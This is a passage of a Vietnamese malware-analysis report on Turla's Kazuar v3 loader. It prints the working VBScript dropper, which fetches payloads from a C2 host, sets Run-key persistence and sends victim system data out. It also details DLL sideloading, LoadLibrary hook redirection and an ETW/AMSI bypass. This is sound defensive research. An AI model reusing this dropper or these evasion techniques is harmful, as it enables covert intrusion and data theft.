+<span class="tok-kw">Set</span> stream = <span class="tok-fn">CreateObject</span>(<span class="tok-str">&quot;ADODB.Stream&quot;</span>)
+stream.Type = <span class="tok-num">1</span>
+stream.<span class="tok-fn">Open</span>
+stream.<span class="tok-fn">Write</span> objHttp.ResponseBody
+stream.<span class="tok-fn">SaveToFile</span> outFile, <span class="tok-num">2</span>
+stream.<span class="tok-fn">Close</span>
+
+conc = host + <span class="tok-str">&quot;/jayb.dadk&quot;</span>
+objHttp.Option(<span class="tok-num">4</span>) = <span class="tok-num">13056</span>
+objHTTP.<span class="tok-fn">Open</span> <span class="tok-str">&quot;GET&quot;</span>, conc, <span class="tok-kw">False</span>
+objHttp.<span class="tok-fn">Send</span>
+outFile=WSHShell.<span class="tok-fn">ExpandEnvironmentStrings</span>(<span class="tok-str">&quot;%LOCALAPPDATA%&quot;</span>) + <span class="tok-str">&quot;\Programs\HP\Printer\Driver\jayb.dadk&quot;</span>
+<span class="tok-kw">Set</span> stream = <span class="tok-fn">CreateObject</span>(<span class="tok-str">&quot;ADODB.Stream&quot;</span>)
+stream.Type = <span class="tok-num">1</span>
+stream.<span class="tok-fn">Open</span>
+stream.<span class="tok-fn">Write</span> objHttp.ResponseBody
+stream.<span class="tok-fn">SaveToFile</span> outFile, <span class="tok-num">2</span>
+stream.<span class="tok-fn">Close</span>
+
+conc = host + <span class="tok-str">&quot;/kgjlj.sil&quot;</span>
+objHttp.Option(<span class="tok-num">4</span>) = <span class="tok-num">13056</span>
+objHTTP.<span class="tok-fn">Open</span> <span class="tok-str">&quot;GET&quot;</span>, conc, <span class="tok-kw">False</span>
+objHttp.<span class="tok-fn">Send</span>
+outFile=WSHShell.<span class="tok-fn">ExpandEnvironmentStrings</span>(<span class="tok-str">&quot;%LOCALAPPDATA%&quot;</span>) + <span class="tok-str">&quot;\Programs\HP\Printer\Driver\kgjlj.sil&quot;</span>
+<span class="tok-kw">Set</span> stream = <span class="tok-fn">CreateObject</span>(<span class="tok-str">&quot;ADODB.Stream&quot;</span>)
+stream.Type = <span class="tok-num">1</span>
+stream.<span class="tok-fn">Open</span>
+stream.<span class="tok-fn">Write</span> objHttp.ResponseBody
+stream.<span class="tok-fn">SaveToFile</span> outFile, <span class="tok-num">2</span>
+stream.<span class="tok-fn">Close</span>
+
+conc = host + <span class="tok-str">&quot;/pkrfsu.ldy&quot;</span>
+objHttp.Option(<span class="tok-num">4</span>) = <span class="tok-num">13056</span>
+objHTTP.<span class="tok-fn">Open</span> <span class="tok-str">&quot;GET&quot;</span>, conc, <span class="tok-kw">False</span>
+objHttp.<span class="tok-fn">Send</span>
+outFile=WSHShell.<span class="tok-fn">ExpandEnvironmentStrings</span>(<span class="tok-str">&quot;%LOCALAPPDATA%&quot;</span>) + <span class="tok-str">&quot;\Programs\HP\Printer\Driver\pkrfsu.ldy&quot;</span>
+<span class="tok-kw">Set</span> stream = <span class="tok-fn">CreateObject</span>(<span class="tok-str">&quot;ADODB.Stream&quot;</span>)
+stream.Type = <span class="tok-num">1</span>
+stream.<span class="tok-fn">Open</span>
+stream.<span class="tok-fn">Write</span> objHttp.ResponseBody
+stream.<span class="tok-fn">SaveToFile</span> outFile, <span class="tok-num">2</span>
+stream.<span class="tok-fn">Close</span>
+
+<span class="tok-fn">CreateObject</span>(<span class="tok-str">&quot;WScript.Shell&quot;</span>).<span class="tok-fn">Run</span>(WSHShell.<span class="tok-fn">ExpandEnvironmentStrings</span>(<span class="tok-str">&quot;%LOCALAPPDATA%&quot;</span>) + <span class="tok-str">&quot;\Programs\HP\Printer\Driver\hpbprndi.exe&quot;</span>)
+<span class="tok-fn">CreateObject</span>(<span class="tok-str">&quot;WScript.Shell&quot;</span>).<span class="tok-fn">RegWrite</span> <span class="tok-str">&quot;HKEY_CURRENT_USER\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\Hewlett Packard Drivers&quot;</span>, <span class="tok-str">&quot;%LOCALAPPDATA%\Programs\HP\Printer\Driver\hpbprndi.exe&quot;</span>, <span class="tok-str">&quot;REG_SZ&quot;</span>
+
+<span class="tok-kw">set</span> objWMIService = <span class="tok-fn">GetObject</span>(<span class="tok-str">&quot;winmgmts:&quot;</span> &amp; <span class="tok-str">&quot;{impersonationLevel=impersonate}!\\&quot;</span> &amp; strComputer)
+<span class="tok-kw">Set</span> colOperatingSystems = objWMIService.<span class="tok-fn">ExecQuery</span>(<span class="tok-str">&quot;Select * from Win32_OperatingSystem&quot;</span>)
+<span class="tok-kw">For</span> <span class="tok-kw">Each</span> objOperatingSystem <span class="tok-kw">in</span> colOperatingSystems
+    info = info &amp; objOperatingSystem.Caption &amp; <span class="tok-type">vbCRLF</span> &amp; _
+           objOperatingSystem.Version &amp; <span class="tok-type">vbCRLF</span> &amp; _
+           <span class="tok-fn">Mid</span>(objOperatingSystem.LastBootUpTime, <span class="tok-num">5</span>, <span class="tok-num">2</span>) &amp; <span class="tok-str">&quot;/&quot;</span> &amp; _
+           <span class="tok-fn">Mid</span>(objOperatingSystem.LastBootUpTime, <span class="tok-num">7</span>, <span class="tok-num">2</span>) &amp; <span class="tok-str">&quot;/&quot;</span> &amp; _
+           <span class="tok-fn">Left</span>(objOperatingSystem.LastBootUpTime,<span class="tok-num">4</span>) &amp; <span class="tok-str">&quot; &quot;</span> &amp; _
+           <span class="tok-fn">Mid</span>(objOperatingSystem.LastBootUpTime, <span class="tok-num">9</span>, <span class="tok-num">2</span>) &amp; <span class="tok-str">&quot;:&quot;</span> &amp; _
+           <span class="tok-fn">Mid</span>(objOperatingSystem.LastBootUpTime, <span class="tok-num">11</span>, <span class="tok-num">2</span>) &amp; <span class="tok-str">&quot; &quot;</span> &amp; <span class="tok-type">vbCRLF</span>
+<span class="tok-kw">Next</span>
+<span class="tok-kw">Set</span> WSHShell = <span class="tok-fn">CreateObject</span>(<span class="tok-str">&quot;WScript.Shell&quot;</span>)
+info = info &amp; WSHShell.<span class="tok-fn">RegRead</span>(<span class="tok-str">&quot;HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Environment\PROCESSOR_ARCHITECTURE&quot;</span>) &amp; <span class="tok-type">vbCRLF</span>
+<span class="tok-kw">Set</span> networkInfo = <span class="tok-fn">CreateObject</span>(<span class="tok-str">&quot;WScript.Network&quot;</span>)
+info = info &amp; networkInfo.ComputerName &amp; <span class="tok-type">vbCRLF</span> &amp; _
+       networkInfo.UserName &amp; <span class="tok-type">vbCRLF</span> &amp; _
+       networkInfo.UserDomain &amp; <span class="tok-type">vbCRLF</span>
+<span class="tok-kw">Set</span> colProcess = objWMIService.<span class="tok-fn">ExecQuery</span>(<span class="tok-str">&quot;Select * from Win32_Process&quot;</span>)
+<span class="tok-kw">For</span> <span class="tok-kw">Each</span> Process <span class="tok-kw">in</span> colProcess
+    info = info &amp; Process.Name &amp; <span class="tok-type">vbCRLF</span>
+<span class="tok-kw">Next</span>
+info = info &amp; <span class="tok-fn">AllFolders</span>(WSHShell.<span class="tok-fn">ExpandEnvironmentStrings</span>(<span class="tok-str">&quot;%LOCALAPPDATA%&quot;</span>) + <span class="tok-str">&quot;\Programs\HP\Printer\Driver\&quot;</span>) &amp; <span class="tok-type">vbCRLF</span>
+
+conc = host + <span class="tok-str">&quot;/requestor.php&quot;</span>
+<span class="tok-kw">Set</span> objHTTP = <span class="tok-fn">CreateObject</span>(<span class="tok-str">&quot;WinHttp.WinHttpRequest.5.1&quot;</span>)
+objHttp.Option(<span class="tok-num">4</span>) = <span class="tok-num">13056</span>
+objHTTP.<span class="tok-fn">Open</span> <span class="tok-str">&quot;POST&quot;</span>, conc, <span class="tok-kw">False</span>
+objHTTP.<span class="tok-fn">SetRequestHeader</span> <span class="tok-str">&quot;User-Agent&quot;</span>, <span class="tok-str">&quot;Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 10.0; Win64; x64; Trident/7.0; .NET4.0C; .NET4.0E)&quot;</span>
+objHTTP.<span class="tok-fn">setRequestHeader</span> <span class="tok-str">&quot;Content-Type&quot;</span>, <span class="tok-str">&quot;text/plain&quot;</span>
+objHTTP.<span class="tok-fn">Send</span> info
+
+<span class="tok-kw">Function</span> <span class="tok-fn">AllFolders</span>(WDir)
+    Rezult=<span class="tok-str">&quot;&quot;</span>
+    <span class="tok-kw">Set</span> F = <span class="tok-fn">CreateObject</span>(<span class="tok-str">&quot;Scripting.FileSystemObject&quot;</span>).<span class="tok-fn">GetFolder</span>(WDir)
+    <span class="tok-kw">Set</span> files = F.Files
+    <span class="tok-kw">For</span> <span class="tok-kw">each</span> item <span class="tok-kw">in</span> files
+        Rezult = Rezult &amp; WDir &amp; <span class="tok-str">&quot;\&quot;</span> &amp; item.Name &amp; <span class="tok-type">vbTab</span> &amp; item.DateCreated &amp; <span class="tok-type">vbTab</span> &amp; item.DateLastModified &amp; <span class="tok-type">vbCRLF</span>
+    <span class="tok-kw">Next</span>
+    <span class="tok-kw">Set</span> SubF = F.SubFolders
+    <span class="tok-kw">For</span> <span class="tok-kw">Each</span> item <span class="tok-kw">In</span> SubF
+        Rezult = Rezult &amp; WDir &amp; <span class="tok-str">&quot;\&quot;</span> &amp; item.Name &amp; <span class="tok-type">vbTab</span> &amp; item.DateCreated &amp; <span class="tok-type">vbTab</span> &amp; item.DateLastModified &amp; <span class="tok-type">vbCRLF</span>
+        Rezult = Rezult + <span class="tok-fn">AllFolders</span>(WDir + <span class="tok-str">&quot;\&quot;</span> + item.Name)
+    <span class="tok-kw">Next</span>
+    <span class="tok-fn">AllFolders</span> = Rezult
+<span class="tok-kw">End</span> <span class="tok-kw">Function</span></code></pre>
+
+  <p>Kịch bản tạo nhiều thư mục lồng nhau dẫn đến đường dẫn cuối cùng <code>%LOCALAPPDATA%\Programs\HP\Printer\Driver</code>. Tiếp theo, một loạt tệp được tải xuống từ máy chủ tại <code>185.126.255[.]132</code> vào thư mục vừa tạo. Bảng dưới đây liệt kê chi tiết các tệp này:</p>
+
+  <div class="table-wrapper">
+    <table>
+      <thead>
+        <tr>
+          <th>SHA-256</th>
+          <th class="ws-nowrap">Tên tệp</th>
+          <th>Mô tả</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td class="hash-cell">34b7df7919dbbe031b5d802accb566ce6e91df4155b1858c3c81e4c003f1168c</td>
+          <td class="ws-nowrap"><code>hpbprndi.exe</code></td>
+          <td>Trình cài đặt driver máy in hợp lệ có chữ ký số của Hewlett-Packard</td>
+        </tr>
+        <tr>
+          <td class="hash-cell">69908f05b436bd97baae56296bf9b9e734486516f9bb9938c2b8752e152315d4</td>
+          <td class="ws-nowrap"><code>hpbprndiLOC.dll</code></td>
+          <td>Native loader</td>
+        </tr>
+        <tr>
+          <td class="hash-cell">befa1695fcee9142738ad34cb0bfb453906a7ed52a73e2d665cf378775433aa8</td>
+          <td class="ws-nowrap"><code>jayb.dadk</code></td>
+          <td>Payload KERNEL Kazuar v3 đã mã hóa</td>
+        </tr>
+        <tr>
+          <td class="hash-cell">458ca514e058fccc55ee3142687146101e723450ebd66575c990ca55f323c769</td>
+          <td class="ws-nowrap"><code>kgjlj.sil</code></td>
+          <td>Payload WORKER Kazuar v3 đã mã hóa</td>
+        </tr>
+        <tr>
+          <td class="hash-cell">b755e4369f1ac733da8f3e236c746eda94751082a3031e591b6643a596a86acb</td>
+          <td class="ws-nowrap"><code>pkrfsu.ldy</code></td>
+          <td>Payload BRIDGE Kazuar v3 đã mã hóa</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <p>Để thực thi native loader mang tên <code>hpbprndiLOC.dll</code>, kịch bản chạy trình cài đặt driver máy in hợp lệ có chữ ký số <code>hpbprndi.exe</code>. Chúng ta sẽ tìm hiểu chi tiết cách kỹ thuật <strong>DLL sideloading</strong> này hoạt động ở phần sau. Nhằm duy trì quyền truy cập (<em>persistence</em>), kịch bản tạo một khóa Registry <code>Run</code> kinh điển với giá trị trỏ tới đường dẫn của trình cài đặt hợp lệ <code>%LOCALAPPDATA%\Programs\HP\Printer\Driver\hpbprndi.exe</code>.</p>
+
+  <p>Cuối cùng, kịch bản thu thập thông tin máy nạn nhân và gửi về tệp tin <code>https://185.126.255[.]132/requestor.php</code> để thông báo cho người vận hành (<em>operator</em>) về ca lây nhiễm kèm dữ liệu trinh sát ban đầu. Các thông tin được gửi đi bao gồm:</p>
+
+  <ul>
+    <li>Hệ điều hành và phiên bản</li>
+    <li>Thời gian hoạt động của máy tính (<em>uptime</em>)</li>
+    <li>Kiến trúc bộ vi xử lý (<em>processor architecture</em>)</li>
+    <li>Tên máy tính và tên người dùng</li>
+    <li>Tên miền người dùng (<em>user domain</em>)</li>
+    <li>Danh sách các tiến trình đang chạy</li>
+    <li>Danh sách tệp và thư mục (kèm ngày tạo và ngày chỉnh sửa cuối) bên trong thư mục vừa tạo <code>%LOCALAPPDATA%\Programs\HP\Printer\Driver\</code></li>
+  </ul>
+
+  <p>Máy chủ mang địa chỉ IP <code>185.126.255[.]132</code> được đặt tại Ukraine bởi cùng nhà cung cấp (<strong>South Park Networks LLC</strong>, vận hành bởi <code>hostiko.com.ua</code>) từng xuất hiện trong một trong các cuộc tấn công do ESET mô tả. Địa chỉ IP này sử dụng chứng chỉ Let's Encrypt cấp cho <code>esetcloud[.]com</code> — một tên miền giả mạo trang web hợp lệ của ESET.</p>
+
+  <div class="page-footer">
+    <span>COMmand &amp; Evade: Kazuar v3 Loader của Turla</span>
+    <span>Trang 1</span>
+  </div>
+</section>
+
+<!-- ==================== TRANG 2 ==================== -->
+<section id="pdf-page-2" class="pdf-page print-break-after" data-page="2">
+  <div class="running-header">
+    <span>COMmand &amp; Evade: Kazuar v3 Loader của Turla</span>
+    <span>Giai đoạn 1: Native Loader</span>
+  </div>
+
+  <h2>Kazuar v3 Loader</h2>
+
+  <p>Sơ đồ dưới đây minh họa giản lược chuỗi thực thi tệp khi trình cài đặt driver máy in hợp lệ có chữ ký số <code>hpbprndi.exe</code> được khởi chạy bởi tệp VBScript:</p>
+
+  <div class="diagram-box">
+    <div class="diagram-title">Sơ đồ 1: Chuỗi thực thi tệp (File Execution Chain)</div>
+    <div class="diagram-flow">
+      <div class="diag-node stage-entry">
+        <div class="diag-node-hdr">
+          <span>Điểm khởi phát: <code>8RWRLT.vbs</code> → <code>hpbprndi.exe</code></span>
+          <span class="diag-pill">HP Signed Binary</span>
+        </div>
+        Kịch bản VBScript tải 5 tệp về <code>%LOCALAPPDATA%\Programs\HP\Printer\Driver</code>, cài persistence qua khóa <code>Run</code> và khởi chạy trình cài đặt hợp lệ <code>hpbprndi.exe</code>.
+      </div>
+      <div class="diag-arrow">↓ DLL Sideloading (MFC Satellite DLL)</div>
+      <div class="diag-node stage-1">
+        <div class="diag-node-hdr">
+          <span>Giai đoạn 1 (Xanh lá): <code>hpbprndiLOC.dll</code> — Native Loader</span>
+          <span class="diag-pill">Stage 1 · Native x64</span>
+        </div>
+        Giải mã 3 tệp <code>jayb.dadk</code>, <code>kgjlj.sil</code>, <code>pkrfsu.ldy</code> vào bộ nhớ; đồng thời giải mã và ghi tệp COM-visible .NET assembly <code>jtjdypzmb.yqg</code> ra đĩa qua <code>ADODB.Stream</code>.
+      </div>
+      <div class="diag-arrow">↓ Kích hoạt qua COM (CoCreateInstance / AppID Surrogate)</div>
+      <div class="diag-node stage-2">
+        <div class="diag-node-hdr">
+          <span>Giai đoạn 2 (Xanh dương): <code>jtjdypzmb.yqg</code> — COM-visible .NET Assembly</span>
+          <span class="diag-pill">Stage 2 · dllhost.exe</span>
+        </div>
+        Chạy cô lập trong tiến trình COM surrogate <code>dllhost.exe</code> (dưới <code>svchost.exe</code>); bypass ETW/AMSI bằng C# delegate, giải mã Rijndael/AES CBC + giải nén RAW inflate.
+      </div>
+      <div class="diag-arrow">↓ Reflective Loading trong bộ nhớ</div>
+      <div class="diag-node stage-3">
+        <div class="diag-node-hdr">
+          <span>Giai đoạn 3 (Đỏ): Ba Payload .NET Kazuar v3</span>
+          <span class="diag-pill">Stage 3 · In-Memory</span>
+        </div>
+        <div class="diag-grid-3" style="margin-top: 8px;">
+          <div class="diag-node stage-3" style="padding: 7px 10px;"><strong><code>KERNEL</code></strong><br>Điều phối chính, keylogging, cấu hình</div>
+          <div class="diag-node stage-3" style="padding: 7px 10px;"><strong><code>WORKER</code></strong><br>Giám sát môi trường &amp; theo dõi AV</div>
+          <div class="diag-node stage-3" style="padding: 7px 10px;"><strong><code>BRIDGE</code></strong><br>Giao tiếp mạng &amp; exfiltration C2</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <p>Khi <code>hpbprndi.exe</code> được thực thi, nó tiến hành <strong>sideload</strong> native loader có tên <code>hpbprndiLOC.dll</code>. Tác giả đã từng viết một bài blog về kỹ thuật sideloading lợi dụng các <strong>MFC satellite DLL</strong> (<em>Malware Sideloading via MFC Satellite DLLs</em>). Native loader đảm nhiệm nhiều tác vụ, trong đó có việc giải mã các payload Kazuar đang bị mã hóa (<code>jayb.dadk</code>, <code>kgjlj.sil</code> và <code>pkrfsu.ldy</code>) vào bộ nhớ (<strong>Giai đoạn 1</strong>, màu xanh lá). Để thực thi các payload Kazuar (.NET) đã giải mã này, loader tiếp tục giải mã, ghi ra đĩa (<em>drop</em>) và chuyển quyền thực thi cho một <strong>COM-visible .NET assembly</strong> mang tên <code>jtjdypzmb.yqg</code> (<strong>Giai đoạn 2</strong>, màu xanh dương). Cuối cùng, các payload Kazuar v3 gồm <code>KERNEL</code>, <code>WORKER</code> và <code>BRIDGE</code> được thực thi (<strong>Giai đoạn 3</strong>, màu đỏ) thông qua COM-visible .NET assembly đó. Các phần tiếp theo sẽ phân tích sâu từng giai đoạn.</p>
+
+  <h2>Giai đoạn 1: Native Loader</h2>
+
+  <p>Native loader <code>hpbprndiLOC.dll</code> là một tệp DLL 64-bit xuất ra (<em>export</em>) 4 hàm:</p>
+
+  <ul>
+    <li><code>Fxmbrfqx</code></li>
+    <li><code>Qtupnngh</code></li>
+    <li><code>Iotnj</code></li>
+    <li><code>Waoqmz</code></li>
+  </ul>
+
+  <p>Chức năng của mã độc được chia nhỏ giữa các hàm export này, với điểm nhập (<em>entry point</em>) <code>DllMain</code> đóng vai trò điều phối. Mã nguồn của native loader bị obfuscate bằng các lời gọi hàm API giả không bao giờ được thực thi, các câu lệnh rẽ nhánh <code>if...else</code> rác, vòng lặp rác đan xen với mã thực. Các chuỗi quan trọng được mã hóa bằng thuật toán dựa trên phép XOR. Tác giả đã xây dựng một kịch bản IDAPython để giải mã toàn bộ chuỗi này (xem phần <strong>Phụ lục</strong>).</p>
+
+  <p>Luồng điều khiển (<em>control flow</em>) diễn ra như sau:</p>
+
+  <div class="diagram-box">
+    <div class="diagram-title">Sơ đồ 2: Luồng điều khiển của Native Loader (hpbprndiLOC.dll)</div>
+    <div class="diagram-flow">
+      <div class="diag-node stage-entry">
+        <div class="diag-node-hdr"><span>Bước 1 · <code>DllMain</code> → <code>Fxmbrfqx</code></span><span class="diag-pill">Suspend Threads</span></div>
+        Đóng băng toàn bộ các luồng khác trong tiến trình để cô lập thực thi và né tránh quét/gỡ lỗi.
+      </div>
+      <div class="diag-arrow">↓</div>
+      <div class="diag-node stage-2">
+        <div class="diag-node-hdr"><span>Bước 2 · <code>DllMain</code> → <code>Qtupnngh</code> (Lần chạy 1)</span><span class="diag-pill">Target Resolution</span></div>
+        Xác định địa chỉ lân cận rồi phân giải địa chỉ đích cuối cùng nằm ở giữa thân hàm <code>Qtupnngh</code>.
+      </div>
+      <div class="diag-arrow">↓</div>
+      <div class="diag-node stage-warn">
+        <div class="diag-node-hdr"><span>Bước 3 · <code>DllMain</code> → <code>Iotnj</code></span><span class="diag-pill">Stack Walk &amp; Backup</span></div>
+        Duyệt stack tìm địa chỉ trả về trong <code>LoadLibraryExA</code> (từ chuỗi <code>LoadLibraryA</code> → <code>LoadLibraryExA</code> → <code>LoadLibraryExW</code>) và sao lưu các byte chỉ thị gốc.
+      </div>
+      <div class="diag-arrow">↓</div>
+      <div class="diag-node stage-3">
+        <div class="diag-node-hdr"><span>Bước 4 · <code>DllMain</code> → <code>Waoqmz</code></span><span class="diag-pill">Patch Return Site</span></div>
+        Ghi đè hook lệnh gọi tại địa chỉ trả về trong <code>LoadLibraryExA</code> trỏ thẳng về đoạn mã giữa hàm <code>Qtupnngh</code>.
+      </div>
+      <div class="diag-arrow">↓ <code>DllMain</code> kết thúc → trả về <code>LoadLibraryExW</code> → <code>LoadLibraryExA</code> kích hoạt hook</div>
+      <div class="diag-node stage-1">
+        <div class="diag-node-hdr"><span>Bước 5 · <code>Qtupnngh</code> (Lần chạy 2)</span><span class="diag-pill">Unhook &amp; Core Payload</span></div>
+        Ghi trả byte gốc về <code>LoadLibraryExA</code> để xóa dấu vết hook, thực hiện bypass ETW/AMSI không vá bộ nhớ, thao tác COM qua WMI/Explorer/ADODB và kích hoạt Kazuar v3.
+      </div>
+    </div>
+  </div>
+
+  <p>Sơ đồ trên thể hiện thứ tự thực thi các hàm theo số thứ tự. Như có thể thấy, hàm <code>Qtupnngh</code> được gọi hai lần. Các lập trình viên của Turla sử dụng một thủ thuật điều hướng luồng điều khiển (<em>control flow redirection</em>) để thực thi đoạn mã nằm ở giữa hàm khi nó được gọi lần thứ hai. Kỹ thuật này cùng các phương pháp trong từng hàm export sẽ được trình bày chi tiết dưới đây.</p>
+
+  <h3>Hàm <code>DllMain</code></h3>
+
+  <p>Như đã đề cập, điểm nhập <code>DllMain</code> chịu trách nhiệm gọi từng hàm export. Nó tận dụng nhiều Windows API có tham số <strong>callback function</strong> (<code>EnumWindows</code>, <code>EnumSystemCodePagesW</code>, <code>EnumResourceTypesW</code>, <code>EnumDesktopsW</code>) theo kiểu lồng nhau để làm rối thêm luồng điều khiển bằng cách chuyển hướng thực thi sang đoạn mã kế tiếp. Hàm này cũng phân giải động (<em>dynamically resolve</em>) các hàm Windows API bổ sung phục vụ bypass ETW, AMSI và làm rối luồng điều khiển. Cuối cùng, <code>DllMain</code> tạo một tệp nhật ký tại đường dẫn <code>%LOCALAPPDATA%\Temp\dksuluc.hpn</code> để ghi lại tiến trình thực thi và thông báo lỗi.</p>
+
+  <h3>Hàm <code>Fxmbrfqx</code></h3>
+
+  <p>Hàm này tạm dừng (<em>suspend</em>) toàn bộ các luồng ngoại trừ luồng hiện tại. Bằng cách đóng băng các luồng khác, mã độc đảm bảo chỉ có mã của nó đang chạy, qua đó né tránh nỗ lực phát hiện, gỡ lỗi (<em>debugging</em>) hoặc phân tích từ các công cụ bảo mật có thể dùng luồng khác để quét hay giám sát tiến trình. Tuy nhiên, phương pháp này còn mang lại những lợi ích khác ngoài việc qua mặt phần mềm bảo mật: khi chỉ chạy duy nhất luồng của mình, mã độc không phải cạnh tranh tài nguyên CPU, giảm nguy cơ bị gián đoạn bởi luồng thực thi hợp lệ bên trong tiến trình <code>hpbprndi.exe</code>, đồng thời hạn chế xung đột và lỗi phát sinh.</p>
+
+  <h3>Các hàm <code>Qtupnngh</code> (lần chạy 1) + <code>Iotnj</code> + <code>Waoqmz</code></h3>
+
+  <p>Ba hàm <code>Qtupnngh</code>, <code>Iotnj</code> và <code>Waoqmz</code> triển khai thủ thuật điều hướng luồng điều khiển lợi dụng chính cơ chế nạp DLL (nạp MFC satellite DLL qua <code>LoadLibraryA</code>). Cơ chế hoạt động gồm 7 bước:</p>
+
+  <ol>
+    <li><strong>Định vị địa chỉ lân cận (<em>Locate Proximal Address</em>):</strong> Lấy một địa chỉ lân cận làm mốc tham chiếu nằm gần địa chỉ đích cuối cùng cần chuyển hướng bên trong <code>Qtupnngh</code>.</li>
+    <li><strong>Phân giải đích cuối (<em>Resolve Final Target</em>):</strong> Dựa vào địa chỉ lân cận trong <code>Qtupnngh</code> để tìm ra địa chỉ đích thực sự mà luồng điều khiển sẽ nhảy tới.</li>
+    <li><strong>Duyệt stack tìm địa chỉ trả về (<em>Stack Walk for Return Address</em>):</strong> Duyệt qua stack để xác định địa chỉ trả về (<em>return address</em>) của hàm gọi <code>LoadLibraryExW</code> (nằm trong <code>LoadLibraryExA</code>). Địa chỉ trả về này được đẩy lên stack trong chuỗi gọi: <code>LoadLibraryA</code> (do <code>hpbprndi.exe</code> gọi) → <code>LoadLibraryExA</code> → <code>LoadLibraryExW</code>.</li>
+    <li><strong>Bảo toàn trạng thái (<em>State Preservation</em>):</strong> Sao lưu các chỉ thị gốc tại địa chỉ trả về vừa tìm thấy trong <code>LoadLibraryExA</code> để có thể khôi phục mã về sau.</li>
+    <li><strong>Chiếm luồng điều khiển (<em>Control Flow Hijack / Hook</em>):</strong> Vá (<em>patch</em>) các byte tại địa chỉ trả về bằng một lệnh gọi tới địa chỉ đích trong <code>Qtupnngh</code>. Khi hệ thống tưởng rằng quá trình nạp DLL đã hoàn tất và tìm cách trả quyền về <code>LoadLibraryA</code>, nó lại kích hoạt "lần chạy thứ hai" của đoạn mã đích bên trong <code>Qtupnngh</code>.</li>
+    <li><strong>Khôi phục (<em>Restoration / Unhook</em>):</strong> Ngay khi việc điều hướng chiếm được luồng thực thi thành công, mã độc ghi trả các byte gốc đã sao lưu về lại <code>LoadLibraryExA</code> nhằm xóa dấu vết hook và phục hồi hoạt động bình thường.</li>
+    <li><strong>Thực thi payload (<em>Payload Execution</em>):</strong> Khi luồng điều khiển đã bị chiếm và hook đã được dọn sạch, chương trình tiến hành chạy logic độc hại chính.</li>
+  </ol>
+
+  <p>Nói cách khác, đúng vào thời điểm quá trình thực thi của DLL độc hại có vẻ như đã chấm dứt và quyền điều khiển được trả lại cho <code>hpbprndi.exe</code> — hay chính xác hơn là <code>LoadLibraryA</code> — nó lại nhảy ngược trở về mã nguồn của mã độc bên trong <code>Qtupnngh</code>.</p>
+
+  <div class="callout is-tip">
+    <p><strong>Mã PoC tham khảo:</strong> Tác giả đã tạo bản PoC cho kỹ thuật điều hướng luồng điều khiển này tại: <a href="https://github.com/TheEnergyStory/LoadLibraryControlFlowRedirection" target="_blank" rel="noopener">https://github.com/TheEnergyStory/LoadLibraryControlFlowRedirection</a></p>
+  </div>
+
+  <div class="page-footer">
+    <span>COMmand &amp; Evade: Kazuar v3 Loader của Turla</span>
+    <span>Trang 2</span>
+  </div>
+</section>
+
+<!-- ==================== TRANG 3 ==================== -->
+<section id="pdf-page-3" class="pdf-page print-break-after" data-page="3">
+  <div class="running-header">
+    <span>COMmand &amp; Evade: Kazuar v3 Loader của Turla</span>
+    <span>Bypass ETW/AMSI &amp; Kỹ thuật COM</span>
+  </div>
+
+  <h3>Hàm <code>Qtupnngh</code> (lần chạy 2)</h3>
+
+  <p>Ở lần chạy thứ hai, hàm này thực thi các tác vụ độc hại cốt lõi. Trước hết, nó triển khai cơ chế bypass ETW và AMSI không vá bộ nhớ (<em>patchless</em>) sử dụng kỹ thuật <strong>hardware breakpoint hooking</strong> nhằm che giấu các hoạt động COM và .NET diễn ra ngay sau đó. Quy trình gồm các bước:</p>
+
+  <ol>
+    <li><strong>Đăng ký Vectored Exception Handler (VEH):</strong> Trình xử lý ngoại lệ chứa logic giả mạo kết quả kiểm tra bảo mật ngay khi gặp breakpoint.</li>
+    <li><strong>Định vị các hàm mục tiêu:</strong> Phân giải địa chỉ bộ nhớ của <code>NtTraceControl</code> (ETW) và <code>AmsiScanBuffer</code> (AMSI). Đây là hai hàm trọng yếu để triệt tiêu telemetry phòng thủ và ngăn chặn phát hiện dựa trên script.</li>
+    <li><strong>Chụp trạng thái luồng:</strong> Gọi <code>GetThreadContext</code> để lấy "bản chụp" (<em>snapshot</em>) trạng thái CPU của luồng hiện tại, cho phép chỉnh sửa các thanh ghi gỡ lỗi phần cứng (<em>hardware debug registers</em> <code>Dr0</code> – <code>Dr7</code>) mà không làm gián đoạn CPU ngay lập tức.</li>
+    <li><strong>Đặt Hardware Breakpoints:</strong> Chỉnh sửa bản chụp cấu trúc <code>CONTEXT</code> trong bộ nhớ để nạp địa chỉ hai hàm mục tiêu ở Bước 2 vào <code>Dr0</code> và <code>Dr1</code>, sau đó kích hoạt chúng bằng cách bật các bit trong <code>Dr7</code>.</li>
+    <li><strong>Áp dụng trạng thái:</strong> Gọi <code>NtContinue</code> để yêu cầu CPU lập tức áp dụng cấu trúc <code>CONTEXT</code> vừa chỉnh sửa. Các hook hardware breakpoint lúc này chính thức "hoạt động" và CPU bắt đầu theo dõi các địa chỉ bộ nhớ mục tiêu.</li>
+    <li><strong>Chặn bắt và giả mạo theo từng hàm:</strong> Khi CPU cố gắng thực thi <code>NtTraceControl</code> hoặc <code>AmsiScanBuffer</code>, một ngoại lệ <em>single step</em> được kích hoạt, tạm dừng luồng và chuyển quyền cho trình xử lý ngoại lệ (VEH). Trình xử lý xác định hàm nào vừa bị chạm và áp dụng logic riêng:
+      <ul>
+        <li><strong>Với ETW:</strong> Mục tiêu là vô hiệu hóa ghi nhật ký. Trình xử lý chỉ cần nhận diện lời gọi và chuẩn bị nhảy qua nó, qua đó "làm mù" hệ thống theo dõi sự kiện mà không trả về lỗi.</li>
+        <li><strong>Với AMSI:</strong> Mục tiêu là qua mặt quá trình quét. Trình xử lý truy xuất vào stack để tìm con trỏ <code>AMSI_RESULT</code> và ghi đè thủ công bằng <code>AMSI_RESULT_CLEAN</code>, đồng thời đặt thanh ghi <code>RAX</code> thành <code>S_OK</code> để báo cho ứng dụng rằng quá trình quét đã hoàn tất an toàn.</li>
